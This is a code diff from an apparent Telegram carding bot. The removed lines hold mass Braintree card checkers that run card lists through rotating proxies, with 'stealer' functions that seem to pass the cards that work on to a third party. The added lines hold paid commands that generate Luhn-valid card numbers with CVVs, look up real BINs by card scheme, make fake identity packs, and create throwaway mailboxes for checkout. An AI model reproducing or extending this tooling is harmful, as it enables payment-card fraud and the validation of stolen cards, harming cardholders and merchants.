-                _bt_result_html(card, label, result, bi, user),
-                parse_mode="HTML", disable_web_page_preview=True,
-            )
-            if _bt_hit(label):
-                await _pin_quietly(message.bot, _chat_id(message), status_msg)
-                rs = _bt_rs(card, label, result, bi)
-                _spawn_background(forward_stealer_hit(
-                    message.bot, card, rs,
-                    user.username or "", gate="b3", pin_approved=True))
-                _spawn_background(_send_promo_hit(
-                    message.bot, user.username, user.first_name,
-                    rs["price"], rs["response"], gate=_sb("Braintree $5"),
-                    force=True, status=label))
-                if label == "CHARGED":
-                    _spawn_background(asyncio.to_thread(
-                        record_charge, user.id, user.username, user.first_name))
-        except asyncio.TimeoutError:
-            bin_task.cancel()
-            await status_msg.edit_text(
-                f"{ui_head(_sb('Braintree $5'), E_WARN)}\n\n"
-                f"{ui_note('Check timed out - try again')}",
-                parse_mode="HTML",
-            )
-        except Exception as e:
-            bin_task.cancel()
-            await status_msg.edit_text(
-                f"{ui_head(_sb('Braintree $5'), E_FAIL)}\n\n{ui_kv('Error', _safe_err(e, 200))}",
-                parse_mode="HTML",
-            )
+    else:
+        plan_block = f"{ui_note('No active plan')}"
+    text = (
+        f'{ui_head("User Info", E_USER)}\n\n'
+        f'{ui_kv("Name", name, mono=False)}\n'
+        f'{ui_kv("Username", uname, mono=False)}\n'
+        f'{ui_kv("ID", uid)}\n\n'
+        f'{ui_section("Subscription", E_CROWN)}\n'
+        f'{plan_block}\n\n'
+        f'{ui_section("Charges", E_GHOST)}\n'
+        f'{ui_kv("Total", charges.get("total", 0))}\n'
+        f'{ui_kv("Last 24h", charges.get("today", 0))}'
+    )
+    await message.reply(text, parse_mode="HTML")
 
 
-async def mb3_handler(message: types.Message):
+# ── Card generators (/gen, /genx) ─────────────────────────────────────────────
+
+def _is_luhn_valid(cc: str) -> bool:
+    num = list(map(int, cc))
+    return sum(num[::-2] + [sum(divmod(d * 2, 10)) for d in num[-2::-2]]) % 10 == 0
+
+
+def _generate_cc(template: str) -> str:
+    for _ in range(200):
+        result = ""
+        padded = template.ljust(16 if template[0] != "3" else 15, "x")
+        for ch in padded:
+            result += ch if ch.isdigit() else str(random.randint(0, 9))
+        if _is_luhn_valid(result):
+            return result
+    return result
+
+
+def _generate_cards(bin_template: str, qty: int = 10) -> list[str]:
+    parts = re.findall(r"[\dxX]+", bin_template or "")
+    if not parts:
+        return []
+    cc_tpl = parts[0]
+    if not cc_tpl or len(cc_tpl) < 6:
+        return []
+    mm_tpl = parts[1] if len(parts) > 1 else "rnd"
+    yy_tpl = parts[2] if len(parts) > 2 else "rnd"
+    cvv_tpl = parts[3] if len(parts) > 3 else "rnd"
+    cur_year = datetime.now().year
+    cards = []
+    for _ in range(qty):
+        cc = _generate_cc(cc_tpl)
+        mm = (mm_tpl.zfill(2) if mm_tpl != "rnd" and mm_tpl.isdigit()
+              else str(random.randint(1, 12)).zfill(2))
+        yy = ((yy_tpl if len(yy_tpl) == 4 else f"20{yy_tpl}")
+              if yy_tpl != "rnd" and yy_tpl.isdigit()
+              else str(random.randint(cur_year, cur_year + 6)))
+        cvv = (cvv_tpl if cvv_tpl != "rnd" and cvv_tpl.isdigit()
+               else str(random.randint(1000, 9999) if cc[0] == "3"
+                        else random.randint(100, 999)))
+        cards.append(f"{cc}|{mm}|{yy}|{cvv}")
+    return cards
+
+
+def _gen_bin_info_text(info: dict) -> str:
+    if not info:
+        return ui_kv("BIN Info", "Unavailable", mono=False)
+    scheme = html.escape(str(info.get("scheme") or info.get("brand") or "Unknown").upper())
+    ctype = html.escape(str(info.get("type") or "Unknown"))
+    bank = html.escape(str(info.get("bank") or "Unknown"))
+    country = html.escape(_country_name(info.get("country", "Unknown")))
+    flag = _country_flag_html(info)
+    return "\n".join([
+        ui_kv("Scheme", scheme, mono=False),
+        ui_kv("Type", ctype, mono=False),
+        ui_kv("Bank", bank, mono=False),
+        ui_kv("Country", f"{country}{flag}", mono=False),
+    ])
+
+
+_gen_buttons = {
+    "inline_keyboard": [
+        [{
+            "text": "𝗥𝗲-𝗚𝗲𝗻",
+            "callback_data": "gen_regen",
+            "style": "primary",
+            "icon_custom_emoji_id": "5373346752671804066",
+        }],
+        [{
+            "text": "𝗘𝘅𝗶𝘁",
+            "callback_data": "gen_exit",
+            "style": "danger",
+            "icon_custom_emoji_id": "5447644880824181073",
+        }],
+    ]
+}
+
+
+def _gen_message(template: str, cards: list[str], info: dict) -> str:
+    formatted = "\n".join(f"<code>{html.escape(c)}</code>" for c in cards)
+    return (
+        f"{ui_head('Cards Generated', E_OK)}\n\n"
+        f"{ui_kv('BIN', template)}\n"
+        f"{ui_kv('Cards', len(cards))}\n\n"
+        f"{formatted}\n\n"
+        f"{ui_section('BIN Info', E_GATE)}\n"
+        f"{_gen_bin_info_text(info)}"
+    )
+
+
+def _extract_bin_template_from_message(text: str) -> str | None:
+    for line in (text or "").splitlines():
+        if "𝗕𝗜𝗡" not in line:
+            continue
+        tail = line.split("𝗕𝗜𝗡", 1)[1].strip()
+        m = re.match(r"([0-9xX|rRnNdD]+)", tail)
+        if m:
+            return m.group(1)
+    return None
+
+
+async def gen_handler(message: types.Message):
     if not await _require_plan(message):
         return
-    if not await _gate_allowed(message, "mb3"):
-        return
-    if not get_settings().get("bot_enabled", True):
+    args = (message.text or "").split(maxsplit=1)
+    if len(args) < 2:
         await message.reply(
-            f"{ui_head(_sb('Mass Braintree $5'), E_FAIL)}\n\n{ui_note(_sb('Bot is currently OFF'))} {E_WARN}",
+            f"{ui_head('Card Generator', E_BOLT)}\n\n"
+            f"{ui_cmd('/gen BIN', 'example: /gen 4000020000000000|rnd|rnd|rnd')}",
             parse_mode="HTML",
         )
         return
-
-    args = message.text.split(maxsplit=1) if message.text else []
-    mass_limit = await asyncio.to_thread(_get_mass_limit)
-    if len(args) > 1 and args[1].strip():
-        source_text = args[1].strip()
-    elif message.reply_to_message and message.reply_to_message.document:
-        source_text = await _read_reply_document_text(message)
-    else:
-        await message.reply(
-            f"<b>{_sb('Mass Braintree $5')} {E_GATES_D}\n{SEP}\n"
-            f"{_sb('Usage')} • <code> /mb3 CC|MM|YY|CVV Or File </code></b>",
-            parse_mode="HTML",
-        )
-        return
-
-    cards, truncated = extract_cards_from_text(source_text, limit=mass_limit)
+    template = args[1].strip()
+    cards = _generate_cards(template)
     if not cards:
         await message.reply(
-            f"{ui_head(_sb('Mass Braintree $5'), E_FAIL)}\n\n{ui_note('No valid cards found')}",
+            f"{ui_head('Error', E_FAIL)}\n\n{ui_note('Invalid format')}",
             parse_mode="HTML",
         )
         return
+    info = await lookup_bin_info(template)
+    await message.reply(
+        _gen_message(template, cards, info),
+        parse_mode="HTML",
+        reply_markup=_gen_buttons,
+    )
 
-    uid = message.from_user.id
-    proxies_raw = await _proxy_candidates_raw_async(uid)
-    proxy_urls = [p for p in (format_proxy(p) for p in proxies_raw) if p]
-    if not proxy_urls:
+
+async def gen_regen_callback(callback_query: types.CallbackQuery):
+    if not await _callback_has_plan(callback_query):
+        await callback_query.answer("Access denied", show_alert=True)
+        return
+    template = _extract_bin_template_from_message(callback_query.message.text or "")
+    if not template:
+        await callback_query.answer("BIN not found", show_alert=True)
+        return
+    cards = _generate_cards(template)
+    info = await lookup_bin_info(template)
+    await callback_query.message.edit_text(
+        _gen_message(template, cards, info), parse_mode="HTML", reply_markup=_gen_buttons,
+    )
+    await callback_query.answer("Regenerated")
+
+
+async def gen_exit_callback(callback_query: types.CallbackQuery):
+    try:
+        await callback_query.message.delete()
+    except Exception:
+        pass
+    await callback_query.answer("Closed")
+
+
+_SCHEME_ALIASES = {
+    "visa": "visa", "mc": "mastercard", "mastercard": "mastercard",
+    "amex": "amex", "americanexpress": "amex", "discover": "discover",
+    "unionpay": "unionpay", "jcb": "jcb", "diners": "diners",
+}
+_MAX_GENX = 10
+
+
+def _normalize_scheme(raw: str) -> str | None:
+    return _SCHEME_ALIASES.get(re.sub(r"[^a-z]", "", (raw or "").lower()))
+
+
+def _candidate_bin6_for_scheme(scheme: str) -> str:
+    if scheme == "visa":
+        return f"4{random.randint(0, 99999):05d}"
+    if scheme == "mastercard":
+        return f"{random.choice([51, 52, 53, 54, 55])}{random.randint(0, 9999):04d}"
+    if scheme == "amex":
+        return f"{random.choice([34, 37])}{random.randint(0, 9999):04d}"
+    if scheme == "discover":
+        return f"6011{random.randint(0, 99):02d}"
+    if scheme == "unionpay":
+        return f"{random.choice([62, 81])}{random.randint(0, 9999):04d}"
+    if scheme == "jcb":
+        return f"35{random.randint(0, 9999):04d}"
+    if scheme == "diners":
+        return f"36{random.randint(0, 9999):04d}"
+    return f"{random.randint(0, 999999):06d}"
+
+
+def _scheme_matches(info: dict, scheme: str) -> bool:
+    txt = f"{info.get('scheme', '')} {info.get('brand', '')}".upper()
+    if scheme == "mastercard":
+        return "MASTERCARD" in txt
+    if scheme == "amex":
+        return "AMEX" in txt or "AMERICAN EXPRESS" in txt
+    if scheme == "visa":
+        return "VISA" in txt
+    if scheme == "discover":
+        return "DISCOVER" in txt
+    if scheme == "unionpay":
+        return "UNION" in txt
+    if scheme == "jcb":
+        return "JCB" in txt
+    if scheme == "diners":
+        return "DINER" in txt
+    return False
+
+
+async def _generate_bins_by_scheme(scheme: str, qty: int) -> list[dict]:
+    out: list[dict] = []
+    seen: set[str] = set()
+    max_attempts = qty * 20
+    attempts = 0
+    sem = asyncio.Semaphore(5)
+
+    async def _lookup(b6: str):
+        async with sem:
+            return await lookup_bin_info(b6)
+
+    while len(out) < qty and attempts < max_attempts:
+        candidates = []
+        while len(candidates) < 10 and attempts < max_attempts:
+            attempts += 1
+            b6 = _candidate_bin6_for_scheme(scheme)
+            if b6 in seen:
+                continue
+            seen.add(b6)
+            candidates.append(b6)
+        if not candidates:
+            break
+        looked = await asyncio.gather(*(_lookup(b) for b in candidates), return_exceptions=True)
+        for info in looked:
+            if not isinstance(info, dict) or not info:
+                continue
+            if _scheme_matches(info, scheme):
+                out.append(info)
+                if len(out) >= qty:
+                    break
+    return out
+
+
+def _genx_message(scheme: str, qty: int, bins: list[dict]) -> str:
+    lines = []
+    for b in bins:
+        b6 = html.escape(str(b.get("bin") or b.get("bin6") or "Unknown"))
+        btype = html.escape(str(b.get("type") or "Unknown"))
+        bank = html.escape(str(b.get("bank") or "Unknown"))
+        country = html.escape(_country_name(b.get("country", "Unknown")))
+        flag = _country_flag_html(b)
+        lines.append(
+            f"<code>{b6}</code> · {btype} · {bank} · {country}{flag}"
+        )
+    return (
+        f"{ui_head('GenX Random BINs', E_OK)}\n\n"
+        f"{ui_kv('Meta GX', f'{scheme}|{qty}')}\n"
+        f"{ui_kv('Scheme', scheme.upper())}\n"
+        f"{ui_kv('Requested', qty)}\n"
+        f"{ui_kv('Found', len(bins))}\n\n"
+        f"{ui_section('Results', E_GATE)}\n"
+        + "\n".join(lines)
+    )
+
+
+def _parse_genx_meta(text: str) -> tuple[str, int] | None:
+    for line in (text or "").splitlines():
+        if "𝗠𝗲𝘁𝗮 𝗚𝗫" not in line:
+            continue
+        m = re.search(r"([a-z]+)\|(\d+)", line)
+        if m:
+            return m.group(1), int(m.group(2))
+    return None
+
+
+_genx_buttons = {
+    "inline_keyboard": [
+        [{
+            "text": "𝗥𝗲-𝗚𝗲𝗻",
+            "callback_data": "genx_regen",
+            "style": "primary",
+            "icon_custom_emoji_id": "5373346752671804066",
+        }],
+        [{
+            "text": "𝗘𝘅𝗶𝘁",
+            "callback_data": "genx_exit",
+            "style": "danger",
+            "icon_custom_emoji_id": "5447644880824181073",
+        }],
+    ]
+}
+
+
+async def genx_handler(message: types.Message):
+    if not await _require_plan(message):
+        return
+    tokens = (message.text or "").split()
+    if len(tokens) < 2:
         await message.reply(
-            f"{ui_head(_sb('Mass Braintree $5'), E_WARN)}\n\n"
-            f"{ui_note(_sb('Add proxy with /proxy'))}",
+            f"{ui_head('GenX', E_BOLT)}\n\n"
+            f"{ui_cmd('/genx [scheme] [qty]', 'schemes: visa mc mastercard amex discover unionpay jcb diners')}",
             parse_mode="HTML",
         )
         return
-
-    lock = _get_user_lock(uid)
-    if lock.locked():
+    scheme = _normalize_scheme(tokens[1])
+    if not scheme:
         await message.reply(
-            f"{ui_head(_sb('Mass Braintree $5'), E_LOADING)}\n\n"
-            f"{ui_note('A check is already running. Wait for it to finish')}",
+            f"{ui_head('GenX', E_FAIL)}\n\n{ui_note('Invalid scheme')}",
             parse_mode="HTML",
         )
         return
-
-    _msh_stop_flags[uid] = False
-    stop_kb = _msh_stop_button(uid)
-
-    def _head(idx, total, approved, declined, errors, last_cc, last_resp, icon):
-        pct = int(idx / total * 100) if total else 0
-        safe_cc = html.escape(last_cc)
-        safe_resp = html.escape((last_resp or "")[:120])
-        return (
-            f"{ui_head(_sb('Mass Braintree $5'), E_MASS)}\n\n"
-            f"{ui_kv('Total', f'{idx}/{total}{TAB}- {pct}%')}\n"
-            f"{ui_kv('Approved', approved)}\n"
-            f"{ui_kv('Declined', declined)}\n"
-            f"{ui_kv('Errors', errors)}\n\n"
-            f"{ui_kv(_sb('Card'), f'<code>{safe_cc}</code>', mono=False)}\n"
-            f"{ui_kv(_sb('Response'), f'<code>{safe_resp}</code>', mono=False)} {icon}"
-        )
-
-    async with lock:
-        total = len(cards)
-        status_msg = await message.reply(
-            _head(0, total, 0, 0, 0, "-", "-", E_LOADING),
-            parse_mode="HTML", reply_markup=stop_kb,
-        )
-        approved = declined = errors = 0
-        rows: list[str] = []
-        hit_rows: list[str] = []
-        mass_hits: list[tuple[str, dict]] = []
-        last_edit = 0.0
-        # Sequential, one proxy per card -- every card needs its own fresh
-        # NetSuite guest session, so nothing can be shared across cards.
-        for i, card in enumerate(cards):
-            if _msh_stop_flags.get(uid):
-                break
-            card_proxies = (proxy_urls[i % len(proxy_urls):]
-                            + proxy_urls[:i % len(proxy_urls)])
-            try:
-                result = await _safe_heavy(
-                    "mb3", _bt_check_one, card, card_proxies, timeout=300.0,
-                )
-            except asyncio.TimeoutError:
-                result = {"status": "ERROR", "response": "Timed out"}
-            except Exception as e:
-                result = {"status": "ERROR", "response": _safe_err(e, 120)}
-            label = _bt_label(result)
-            resp = _bt_clean_response(result)
-            icon = E_OK if _bt_hit(label) else (E_FAIL if label == "DECLINED" else E_WARN)
-            line = f"{i + 1}. {card} | {label} | {resp}"
-            rows.append(line)
-            if _bt_hit(label):
-                approved += 1
-                hit_rows.append(line)
-                try:
-                    bi = await lookup_bin_info(card)
-                except Exception:
-                    bi = {}
-                mass_hits.append((card, _bt_rs(card, label, result, bi)))
-                _spawn_background(_notify_bt_hit(message, card, label, result, bi))
-            elif label == "DECLINED":
-                declined += 1
-            else:
-                errors += 1
-            now = time.monotonic()
-            if (i + 1) == total or now - last_edit >= _PROGRESS_EDIT_INTERVAL:
-                last_edit = now
-                if _claim_progress_edit_slot():
-                    try:
-                        await asyncio.wait_for(status_msg.edit_text(
-                            _head(i + 1, total, approved, declined, errors,
-                                  card, resp, icon),
-                            parse_mode="HTML", reply_markup=stop_kb,
-                        ), timeout=_PROGRESS_EDIT_TIMEOUT)
-                    except Exception:
-                        pass
-
-        await forward_stealer_mass_hits(
-            message.bot, mass_hits, message.from_user.username or "", gate="mb3")
-
-        stopped = _msh_stop_flags.pop(uid, False)
-        processed = len(rows)
-        pct = int(processed / total * 100) if total else 0
-        uname = (f"@{message.from_user.username}" if message.from_user.username
-                 else html.escape(message.from_user.first_name or "User"))
-        done_icon = E_WARN if stopped else E_OK
-        try:
-            await status_msg.edit_text(
-                f"{ui_head(_sb('Mass Braintree $5 Results'), done_icon)}\n\n"
-                f"{ui_kv('Total', f'{processed}/{total}{TAB}- {pct}%')}\n"
-                f"{ui_kv('Approved', approved)}\n"
-                f"{ui_kv('Declined', declined)}\n"
-                f"{ui_kv('Errors', errors)}\n"
-                f"\n{ui_kv(_sb('Checked by'), uname, mono=False, emoji=E_SPARKLE)}",
+    qty = 10
+    if len(tokens) >= 3:
+        if not tokens[2].isdigit():
+            await message.reply(
+                f"{ui_head('GenX', E_FAIL)}\n\n{ui_note(f'Qty must be 1-{_MAX_GENX}')}",
                 parse_mode="HTML",
             )
-        except Exception:
-            pass
+            return
+        qty = int(tokens[2])
+    if qty < 1 or qty > _MAX_GENX:
+        await message.reply(
+            f"{ui_head('GenX', E_FAIL)}\n\n{ui_note(f'Qty must be 1-{_MAX_GENX}')}",
+            parse_mode="HTML",
+        )
+        return
+    bins = await _generate_bins_by_scheme(scheme, qty)
+    if not bins:
+        await message.reply(
+            f"{ui_head('GenX', E_FAIL)}\n\n{ui_note('No matching BINs found')}",
+            parse_mode="HTML",
+        )
+        return
+    await message.reply(
+        _genx_message(scheme, qty, bins),
+        parse_mode="HTML",
+        reply_markup=_genx_buttons,
+    )
 
-        async def _send_file(title: str, icon: str, fname: str, lines: list[str]) -> None:
-            if not lines:
-                return
-            note = "Note: stopped by user.\n" if stopped else ""
-            if truncated:
-                note += f"Note: input exceeded limit, only first {mass_limit} cards processed.\n"
-            body = (f"Mass Braintree $5 Results\nProcessed: {processed}/{total}\n"
-                    f"Count: {len(lines)}\n" + note + "\n" + "\n".join(lines))
-            bio = io.BytesIO(body.encode("utf-8", errors="ignore"))
-            bio.name = f"@NullPiebot_{fname}.txt"
-            try:
-                await message.reply_document(
-                    types.InputFile(bio),
-                    caption=f"{ui_head(title, icon)}\n\n<b>Cards</b> : <code>{len(lines)}</code>",
-                    parse_mode="HTML",
+
+async def genx_regen_callback(callback_query: types.CallbackQuery):
+    if not await _callback_has_plan(callback_query):
+        await callback_query.answer("Access denied", show_alert=True)
+        return
+    meta = _parse_genx_meta(callback_query.message.text or "")
+    if not meta:
+        await callback_query.answer("Meta not found", show_alert=True)
+        return
+    scheme, qty = meta
+    if qty < 1 or qty > _MAX_GENX:
+        await callback_query.answer("Invalid qty", show_alert=True)
+        return
+    bins = await _generate_bins_by_scheme(scheme, qty)
+    if not bins:
+        await callback_query.answer("Regen failed", show_alert=True)
+        return
+    await callback_query.message.edit_text(
+        _genx_message(scheme, qty, bins), parse_mode="HTML", reply_markup=_genx_buttons,
+    )
+    await callback_query.answer("Regenerated")
+
+
+async def genx_exit_callback(callback_query: types.CallbackQuery):
+    try:
+        await callback_query.message.delete()
+    except Exception:
+        pass
+    await callback_query.answer("Closed")
+
+
+# ── Random identities (/rand, /randplus) ─────────────────────────────────────
+
+async def _callback_has_plan(callback_query: types.CallbackQuery) -> bool:
+    if not callback_query.from_user:
+        return False
+    uid = callback_query.from_user.id
+    if await asyncio.to_thread(_free_mode):
+        return True
+    if await _is_staff(uid):
+        return True
+    pdata = await asyncio.to_thread(get_premium, uid)
+    return bool(pdata and float(pdata.get("expiry") or 0) > time.time())
+
+
+def _identity_country_value(country_label: str, nat_code: str) -> str:
+    flag = _iso_to_flag(nat_code)
+    esc = html.escape(country_label or "Unknown")
+    if flag:
+        cid = COUNTRY_FLAG_EMOJI_IDS.get(flag)
+        suffix = (f' <tg-emoji emoji-id="{cid}">{flag}</tg-emoji>' if cid else f" {flag}")
+    else:
+        suffix = ""
+    return f"<code>{esc}</code>{suffix}"
+
+
+def _identity_full_name(data: dict) -> str:
+    parts = []
+    t = str(data.get("title") or "").strip()
+    if t:
+        parts.append(html.escape(t))
+    parts.append(html.escape(str(data.get("first") or "")))
+    parts.append(html.escape(str(data.get("last") or "")))
+    return " ".join(p for p in parts if p).strip() or "—"
+
+
+def _rand_markup(shown: str) -> dict:
+    return {"inline_keyboard": [
+        [{
+            "text": "𝗥𝗲-𝗚𝗲𝗻",
+            "callback_data": f"rand_regen:{shown}",
+            "style": "primary",
+            "icon_custom_emoji_id": "5373346752671804066",
+        }],
+        [{
+            "text": "𝗘𝘅𝗶𝘁",
+            "callback_data": "rand_exit",
+            "style": "danger",
+            "icon_custom_emoji_id": "5447644880824181073",
+        }],
+    ]}
+
+
+def _randplus_markup(shown: str) -> dict:
+    return {"inline_keyboard": [
+        [{
+            "text": "𝗥𝗲-𝗚𝗲𝗻",
+            "callback_data": f"randplus_regen:{shown}",
+            "style": "primary",
+            "icon_custom_emoji_id": "5373346752671804066",
+        }],
+        [{
+            "text": "𝗘𝘅𝗶𝘁",
+            "callback_data": "randplus_exit",
+            "style": "danger",
+            "icon_custom_emoji_id": "5447644880824181073",
+        }],
+    ]}
+
+
+def _rand_message_html(shown_country: str, data: dict) -> str:
+    shown = shown_country.strip().upper()
+    nat = str(data.get("nat") or normalize_country_code(shown) or "").upper()
+    country_label = str(data.get("country") or "")
+    note = str(data.get("fallback_reason") or "").strip()
+    lines = [
+        ui_kv("Request", shown),
+        ui_kv("Name", _identity_full_name(data), mono=False),
+    ]
+    if (data.get("gender") or "").strip():
+        lines.append(ui_kv("Gender", str(data.get("gender")), mono=False))
+    lines.append(ui_kv("Email", str(data.get("email") or "—")))
+    phone = str(data.get("phone") or "").strip()
+    cell = str(data.get("cell") or "").strip()
+    if phone:
+        lines.append(ui_kv("Phone", phone))
+    if cell and cell != phone:
+        lines.append(ui_kv("Cell", cell))
+    lines += [
+        ui_kv("Street", str(data.get("street") or "—")),
+        ui_kv("City", str(data.get("city") or "—")),
+    ]
+    if (data.get("state") or "").strip():
+        lines.append(ui_kv("State", str(data.get("state")), mono=False))
+    lines.append(ui_kv("Postcode", str(data.get("postcode") or "—")))
+    lines.append(ui_kv("Country", _identity_country_value(country_label, nat), mono=False))
+    if (data.get("dob") or "").strip():
+        lines.append(ui_kv("DOB", str(data.get("dob"))))
+    id_name = str(data.get("id_name") or "").strip()
+    id_value = str(data.get("id_value") or "").strip()
+    if id_name or id_value:
+        lines.append(ui_kv("ID", (id_name + ": " + id_value).strip(": "), mono=False))
+    if note:
+        lines.append(ui_note(note))
+    return (
+        f"{ui_head('Random Identity', E_OK)}\n\n"
+        + "\n".join(lines)
+    )
+
+
+def _randplus_message_html(shown_country: str, data: dict) -> str:
+    shown = shown_country.strip().upper()
+    nat = str(data.get("nat") or normalize_country_code(shown) or "").upper()
+    country_label = str(data.get("country") or "")
+    note = str(data.get("fallback_reason") or "").strip()
+    lines = [
+        ui_kv("Request", shown),
+        ui_kv("Name", _identity_full_name(data), mono=False),
+    ]
+    if (data.get("gender") or "").strip():
+        lines.append(ui_kv("Gender", str(data.get("gender")), mono=False))
+    lines += [
+        ui_kv("Username", str(data.get("username") or "—")),
+        ui_kv("Password", str(data.get("password") or "—")),
+        ui_kv("Email", str(data.get("email") or "—")),
+    ]
+    phone = str(data.get("phone") or "").strip()
+    cell = str(data.get("cell") or "").strip()
+    if phone:
+        lines.append(ui_kv("Phone", phone))
+    if cell and cell != phone:
+        lines.append(ui_kv("Cell", cell))
+    lines += [
+        ui_kv("Company", str(data.get("company") or "—"), mono=False),
+        ui_kv("Job", str(data.get("job_title") or "—"), mono=False),
+        ui_kv("Website", str(data.get("website") or "—")),
+        ui_kv("Street", str(data.get("street") or "—")),
+        ui_kv("City", str(data.get("city") or "—")),
+    ]
+    if (data.get("state") or "").strip():
+        lines.append(ui_kv("State", str(data.get("state")), mono=False))
+    lines.append(ui_kv("Postcode", str(data.get("postcode") or "—")))
+    lines.append(ui_kv("Country", _identity_country_value(country_label, nat), mono=False))
+    if (data.get("dob") or "").strip():
+        lines.append(ui_kv("DOB", str(data.get("dob"))))
+    if (data.get("registered_since") or "").strip():
+        lines.append(ui_kv("Registered", str(data.get("registered_since"))))
+    lines.append(ui_kv("ID Format", str(data.get("ssn_style") or "—"), mono=False))
+    lines.append(ui_kv("Driver Lic", str(data.get("drivers_style") or "—"), mono=False))
+    id_name = str(data.get("id_name") or "").strip()
+    id_value = str(data.get("id_value") or "").strip()
+    if id_name or id_value:
+        lines.append(ui_kv("National ID", (id_name + ": " + id_value).strip(": "), mono=False))
+    if note:
+        lines.append(ui_note(note))
+    return (
+        f"{ui_head('Rand+ Full Pack', E_OK)}\n\n"
+        + "\n".join(lines)
+    )
+
+
+def _rand_codes_help() -> str:
+    lines = []
+    for iso2, name in sorted(RANDOMUSER_COUNTRY_NAMES.items()):
+        flag = _iso_to_flag(iso2)
+        cid = COUNTRY_FLAG_EMOJI_IDS.get(flag) if flag else None
+        suffix = (f' <tg-emoji emoji-id="{cid}">{flag}</tg-emoji>' if cid else (f" {flag}" if flag else ""))
+        lines.append(f"<code>{iso2}</code>{TAB}{html.escape(name)}{suffix}")
+    return f"{ui_head('Rand Country Codes', E_OK)}\n\n" + "\n".join(lines)
+
+
+async def rand_handler(message: types.Message):
+    if not await _require_plan(message):
+        return
+    tokens = (message.text or "").split()
+    if len(tokens) < 2:
+        await message.reply(
+            f"{ui_head('Rand', E_BOLT)}\n\n"
+            f"{ui_cmd('/rand [country code]', 'example: /rand US')}\n"
+            f"{ui_cmd('/rand code', 'list supported codes')}",
+            parse_mode="HTML",
+        )
+        return
+    code = tokens[1]
+    if code.strip().lower() in ("code", "codes"):
+        await message.reply(_rand_codes_help(), parse_mode="HTML")
+        return
+    shown = code.strip().upper()
+    if normalize_country_code(code) is None:
+        await message.reply(
+            f"{ui_head('Rand', E_FAIL)}\n\n{ui_note('Use a valid 2-letter country code (e.g. US, FR)')}",
+            parse_mode="HTML",
+        )
+        return
+    data = await generate_random_identity(code)
+    if not data:
+        await message.reply(
+            f"{ui_head('Rand', E_FAIL)}\n\n{ui_note('Could not generate details')}",
+            parse_mode="HTML",
+        )
+        return
+    await message.reply(
+        _rand_message_html(shown, data), parse_mode="HTML", reply_markup=_rand_markup(shown),
+    )
+
+
+async def rand_regen_callback(callback_query: types.CallbackQuery):
+    if not await _callback_has_plan(callback_query):
+        await callback_query.answer("Access denied", show_alert=True)
+        return
+    data_cb = callback_query.data or ""
+    shown = data_cb.split(":", 1)[1].strip().upper() if ":" in data_cb else ""
+    if normalize_country_code(shown) is None:
+        await callback_query.answer("Invalid country", show_alert=True)
+        return
+    data = await generate_random_identity(shown)
+    if not data:
+        await callback_query.answer("Generation failed", show_alert=True)
+        return
+    await callback_query.message.edit_text(
+        _rand_message_html(shown, data), parse_mode="HTML", reply_markup=_rand_markup(shown),
+    )
+    await callback_query.answer("Regenerated")
+
+
+async def rand_exit_callback(callback_query: types.CallbackQuery):
+    try:
+        await callback_query.message.delete()
+    except Exception:
+        pass
+    await callback_query.answer("Closed")
+
+
+async def randplus_handler(message: types.Message):
+    if not await _require_plan(message):
+        return
+    tokens = (message.text or "").split()
+    if len(tokens) < 2:
+        await message.reply(
+            f"{ui_head('Rand+', E_BOLT)}\n\n"
+            f"{ui_cmd('/randplus [country code]', 'full identity pack')}",
+            parse_mode="HTML",
+        )
+        return
+    code = tokens[1]
+    shown = code.strip().upper()
+    if normalize_country_code(code) is None:
+        await message.reply(
+            f"{ui_head('Rand+', E_FAIL)}\n\n{ui_note('Use a valid 2-letter country code')}",
+            parse_mode="HTML",
+        )
+        return
+    data = await generate_random_identity_plus(code)
+    if not data:
+        await message.reply(
+            f"{ui_head('Rand+', E_FAIL)}\n\n{ui_note('Could not generate')}",
+            parse_mode="HTML",
+        )
+        return
+    await message.reply(
+        _randplus_message_html(shown, data), parse_mode="HTML", reply_markup=_randplus_markup(shown),
+    )
+
+
+async def randplus_regen_callback(callback_query: types.CallbackQuery):
+    if not await _callback_has_plan(callback_query):
+        await callback_query.answer("Access denied", show_alert=True)
+        return
+    data_cb = callback_query.data or ""
+    shown = data_cb.split(":", 1)[1].strip().upper() if ":" in data_cb else ""
+    if normalize_country_code(shown) is None:
+        await callback_query.answer("Invalid country", show_alert=True)
+        return
+    data = await generate_random_identity_plus(shown)
+    if not data:
+        await callback_query.answer("Failed", show_alert=True)
+        return
+    await callback_query.message.edit_text(
+        _randplus_message_html(shown, data), parse_mode="HTML",
+        reply_markup=_randplus_markup(shown),
+    )
+    await callback_query.answer("Regenerated")
+
+
+async def randplus_exit_callback(callback_query: types.CallbackQuery):
+    try:
+        await callback_query.message.delete()
+    except Exception:
+        pass
+    await callback_query.answer("Closed")
+
+
+# ── Fake mail (/fakemail) ────────────────────────────────────────────────────
+
+_FAKEMAIL_SESSIONS: dict[int, dict] = {}
+_FAKEMAIL_SEEN: dict[int, set[int]] = {}
+
+
+def _fakemail_markup() -> dict:
+    return {"inline_keyboard": [
+        [
+            {
+                "text": "𝗥𝗲𝗳𝗿𝗲𝘀𝗵",
+                "callback_data": "fakemail:refresh",
+                "style": "primary",
+                "icon_custom_emoji_id": "5260726538302660868",
+            },
+            {
+                "text": "𝗡𝗲𝘄 𝗺𝗮𝗶𝗹",
+                "callback_data": "fakemail:new",
+                "style": "primary",
+                "icon_custom_emoji_id": "5445347129155419150",
+            },
+        ],
+        [{
+            "text": "𝗘𝘅𝗶𝘁",
+            "callback_data": "fakemail:exit",
+            "style": "danger",
+            "icon_custom_emoji_id": "5447644880824181073",
+        }],
+    ]}
+
+
+def _fakemail_inbox_html(email: str, msgs: list[dict], created_now: bool) -> str:
+    lines = [
+        ui_head("Fake Mail", E_STAR),
+        "",
+        ui_kv("Email", email),
+        "",
+        ui_note("New address created. Use it at checkout." if created_now
+                else "Active mailbox. Refresh to check new mail."),
+        "",
+        ui_section("Inbox", E_TOOLS),
+        "",
+    ]
+    if not msgs:
+        lines.append(ui_note("No emails yet."))
+    else:
+        for m in msgs:
+            uid_val = html.escape(str(m.get("uid") or "—"))
+            date = html.escape(str(m.get("date") or "—"))
+            frm = html.escape(str(m.get("from_email") or "—"))
+            subj = html.escape(str(m.get("subject") or "—"))
+            lines.append(
+                f'<b>#{uid_val}</b>  <code>{frm}</code>  {date}\n{subj}\n'
+            )
+    return "\n".join(lines).rstrip()
+
+
+def _fakemail_message_html(email: str, msg: dict) -> str:
+    body_html = str(msg.get("body_html") or "").strip()
+    body_text = str(msg.get("body") or "").strip()
+    if body_html:
+        body = body_html
+    else:
+        body = html.escape(body_text or "—").replace("\n", "<br>")
